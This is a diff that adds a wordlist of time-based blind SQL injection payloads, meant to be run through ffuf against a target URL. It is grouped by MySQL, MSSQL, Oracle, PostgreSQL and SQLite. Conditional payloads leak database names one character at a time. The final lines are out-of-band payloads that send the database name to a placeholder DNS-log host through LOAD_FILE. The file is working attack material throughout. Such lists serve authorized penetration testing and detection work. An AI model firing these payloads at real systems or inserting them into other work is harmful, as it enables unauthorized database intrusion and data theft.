@@ -1,0 +1,69 @@
+# SQL Injection - Time-Based Blind Payloads
+# Usage: ffuf -u URL -w time-based.txt -mr "timeout|delay"
+
+# MySQL
+' AND SLEEP(5)--
+' AND SLEEP(5)#
+' AND SLEEP(5) AND '1'='1
+' AND (SELECT SLEEP(5))--
+' AND (SELECT SLEEP(5) FROM DUAL)--
+' AND (SELECT * FROM (SELECT SLEEP(5))a)--
+' AND BENCHMARK(5000000,MD5('a'))--
+' AND BENCHMARK(5000000,SHA1('a'))--
+" AND SLEEP(5)--
+" AND SLEEP(5)#
+) AND SLEEP(5)--
+') AND SLEEP(5)--
+")) AND SLEEP(5)--
+')) AND SLEEP(5)--
+1 AND SLEEP(5)--
+1' AND SLEEP(5)--
+1" AND SLEEP(5)--
+1)) AND SLEEP(5)--
+1')) AND SLEEP(5)--
+
+# MySQL - Conditional time-based
+' AND IF(1=1,SLEEP(5),0)--
+' AND IF(ASCII(SUBSTRING((SELECT database()),1,1))>100,SLEEP(5),0)--
+' AND (SELECT CASE WHEN (1=1) THEN SLEEP(5) ELSE 1 END)--
+' AND (SELECT CASE WHEN (ASCII(SUBSTRING((SELECT database()),1,1))>100) THEN SLEEP(5) ELSE 1 END)--
+
+# MySQL - Nested sleep (anti-filter)
+' AND (SELECT * FROM (SELECT SLEEP(5))a)--
+id=(select(2)from(select(sleep(8)))v)
+' AND (SELECT SLEEP(5) FROM information_schema.tables LIMIT 1)--
+
+# MSSQL
+'; WAITFOR DELAY '0:0:5'--
+'; WAITFOR DELAY '0:0:5' WAITFOR--
+'; WAITFOR DELAY '00:00:05'--
+' WAITFOR DELAY '0:0:5'--
+1; WAITFOR DELAY '0:0:5'--
+1'; WAITFOR DELAY '0:0:5'--
+
+# MSSQL - Conditional
+'; IF (1=1) WAITFOR DELAY '0:0:5'--
+'; IF (SELECT COUNT(*) FROM sys.tables)>0 WAITFOR DELAY '0:0:5'--
+
+# Oracle
+' AND dbms_pipe.receive_message('a',5)=1--
+' AND dbms_pipe.receive_message(('a'),5)=1--
+' AND dbms_lock.sleep(5)=1--
+
+# PostgreSQL
+'; SELECT pg_sleep(5)--
+'; SELECT pg_sleep(5) AND '1'='1
+' AND (SELECT pg_sleep(5))--
+' OR (SELECT pg_sleep(5)) IS NOT NULL--
+
+# PostgreSQL - Conditional
+'; SELECT CASE WHEN (1=1) THEN pg_sleep(5) ELSE pg_sleep(0) END--
+'; SELECT CASE WHEN (SELECT COUNT(*) FROM information_schema.tables)>0 THEN pg_sleep(5) ELSE pg_sleep(0) END--
+
+# SQLite
+' AND (SELECT LIKE('ABCDEFG',UPPER(HEX(RANDOMBLOB(500000000/2)))))--
+' AND (SELECT 1 FROM (SELECT SQLITE_VERSION())a)--
+
+# Generic / OOB alternatives
+'; SELECT LOAD_FILE(CONCAT('\\\\',(SELECT database()),'.YOURDNSLOG\\test'))--
+' AND (SELECT LOAD_FILE(CONCAT('\\\\',(SELECT database()),'.YOURDNSLOG\\test')))--
